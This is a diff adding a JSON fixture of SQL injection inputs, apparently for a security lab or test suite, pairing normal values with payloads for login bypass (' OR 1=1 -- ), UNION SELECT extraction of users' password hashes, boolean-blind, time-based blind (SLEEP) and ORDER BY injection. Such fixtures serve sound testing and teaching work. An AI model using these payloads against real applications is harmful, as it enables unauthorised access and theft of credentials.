@@ -1,0 +1,49 @@
+{
+    "auth": {
+        "normal": {
+            "username": "admin",
+            "password": "Admin@123!"
+        },
+        "injection": {
+            "username": "admin",
+            "password": "' OR 1=1 -- "
+        }
+    },
+    "numeric": {
+        "normal": "1",
+        "injection": "1 OR 1=1"
+    },
+    "union": {
+        "normal": "1",
+        "absent": "99999",
+        "injection": "-1 UNION SELECT id, username, email, password_hash, role, created_at FROM users",
+        "incompatible": "-1 UNION SELECT id, username FROM users"
+    },
+    "errors": {
+        "normal": "LAB100002000135",
+        "injection": "'"
+    },
+    "blindBoolean": {
+        "normal": {
+            "sender_id": "1",
+            "receiver_id": "3"
+        },
+        "trueCondition": "1 AND (SELECT COUNT(*) FROM users WHERE role = 'admin') > 0",
+        "falseCondition": "1 AND (SELECT COUNT(*) FROM users WHERE role = 'unknown_role') > 0"
+    },
+    "blindTime": {
+        "normal": "admin@example.com",
+        "trueCondition": "missing@example.com' OR IF(EXISTS(SELECT 1 FROM users WHERE role='admin'), SLEEP(1), 0)=0 LIMIT 1 -- ",
+        "falseCondition": "missing@example.com' OR IF(EXISTS(SELECT 1 FROM users WHERE role='unknown_role'), SLEEP(1), 0)=0 LIMIT 1 -- "
+    },
+    "orderBy": {
+        "normal": {
+            "sort": "id",
+            "direction": "ASC"
+        },
+        "injection": {
+            "sort": "IF(EXISTS(SELECT 1 FROM users WHERE username='admin'), balance, id)",
+            "direction": "DESC"
+        }
+    }
+}
